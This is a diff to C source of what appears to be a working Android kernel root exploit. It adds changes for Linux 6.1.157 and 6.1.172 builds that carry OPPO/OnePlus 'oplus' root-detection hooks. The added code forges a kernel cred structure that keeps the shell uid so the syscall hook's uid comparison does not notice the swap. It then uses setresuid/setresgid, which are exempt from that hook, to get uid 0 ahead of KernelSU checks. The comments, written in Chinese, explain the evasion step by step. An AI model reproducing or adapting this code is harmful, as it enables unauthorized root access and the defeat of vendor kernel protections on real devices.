@@ -5101,6 +5101,26 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             memcpy(g_cred_blob, icred, CRED_SIZE);
             memcpy(g_cred_blob, &usage, 8);
             memset(g_cred_blob + CR_RCU_OFF, 0, CR_RCU_SIZE);
+            if (strncmp(g_prof.release, "6.1.157-", 8) == 0
+                || strncmp(g_prof.release, "6.1.172-", 8) == 0) {
+                /* 6.1 的 oplus_hook_syscall 在每条非 set*uid/gid 系统调用的
+                 * 进入/返回比较 uid/euid/fsuid（is_unlocked()==0 时）。cred
+                 * 交换是在 write() 里完成的：进入时 uid=2000，返回时必须还是
+                 * 2000 才不会被 oplus_root_check_succ 杀掉。所以 6.1.157 /
+                 * 6.1.172 上假 cred 的 uid/euid/suid/fsuid 保持当前值，
+                 * gid/sgid/egid/fsgid 留 init_cred 模板的 0（钩子不比较它们，
+                 * getgid()==0 用来验证交换落地）；等 guard 卸掉后再用
+                 * setresuid(0,0,0)（钩子豁免名单里的系统调用）把 uid 置 0。 */
+                unsigned u0 = (unsigned)getuid();
+                unsigned e0 = (unsigned)geteuid();
+
+                memcpy(g_cred_blob + CR_UID, &u0, 4);
+                memcpy(g_cred_blob + CR_UID + 8, &u0, 4);      /* suid */
+                memcpy(g_cred_blob + CR_EUID, &e0, 4);
+                memcpy(g_cred_blob + CR_EUID + 8, &e0, 4);     /* fsuid */
+                printf("[*] same-uid fake cred uid=%u euid=%u\n", u0, e0);
+                PLOG("same-uid fake cred uid=%u euid=%u\n", u0, e0);
+            }
             g_cred_blob_on = 1;
         }
         fake = base + UHID_DATA_OFF + C_OFF_FAKE;
@@ -5151,8 +5171,15 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                        (unsigned)getuid(), (unsigned)getgid());
                 PLOG("swap %d uid=%u gid=%u\n", i + 1, (unsigned)getuid(),
                      (unsigned)getgid());
-                if (getuid() == 0 && getgid() == 0)
+                if (strncmp(g_prof.release, "6.1.157-", 8) == 0
+                    || strncmp(g_prof.release, "6.1.172-", 8) == 0) {
+                    /* same-uid 假 cred：uid 还是 2000，gid 来自 init_cred
+                     * 模板（0）—— getgid()==0 就是交换落地的证明。 */
+                    if (getgid() == 0 && getegid() == 0)
+                        ok = 1;
+                } else if (getuid() == 0 && getgid() == 0) {
                     ok = 1;
+                }
                 if (!ok && g_uchain && !ufail) {
                     printf("[!] uinput chain miss; pad chain fallback\n");
                     PLOG("uinput swap miss; pad fallback\n");
@@ -5276,6 +5303,26 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             if (!landed)
                 abort_armed_and_park("real_cred did not take the forged cred");
             printf("[+] cred == real_cred (cap_effective=%#llx)\n", eff);
+        }
+
+        /* 10c. 6.1.157 / 6.1.172：假 cred 的 uid/euid/fsuid 一直是 2000（避开
+         * 6.1 系统调用钩子的 uid 变化比较）。guard 已在 step 10 之后卸掉，
+         * cred == real_cred 也修好了；现在用 setresuid/setresgid —— 它们在
+         * oplus_hook_syscall 的豁免名单里（scno 为 set*uid/gid 时整段比较
+         * 都不做）—— 把 uid/euid/suid/fsuid 置 0，后面的 ksu 前置检查
+         * （getuid()==0）才过。 */
+        if (strncmp(g_prof.release, "6.1.157-", 8) == 0
+            || strncmp(g_prof.release, "6.1.172-", 8) == 0) {
+            long r1, r2;
+
+            errno = 0;
+            r1 = syscall(__NR_setresuid, 0, 0, 0);
+            errno = 0;
+            r2 = syscall(__NR_setresgid, 0, 0, 0);
+            printf("[*] setresuid rc=%ld setresgid rc=%ld uid=%u euid=%u\n",
+                   r1, r2, (unsigned)getuid(), (unsigned)geteuid());
+            PLOG("setresuid rc=%ld setresgid rc=%ld uid=%u euid=%u\n",
+                 r1, r2, (unsigned)getuid(), (unsigned)geteuid());
         }
 
         /* 11. setcon while still permissive.  The kernel takes the
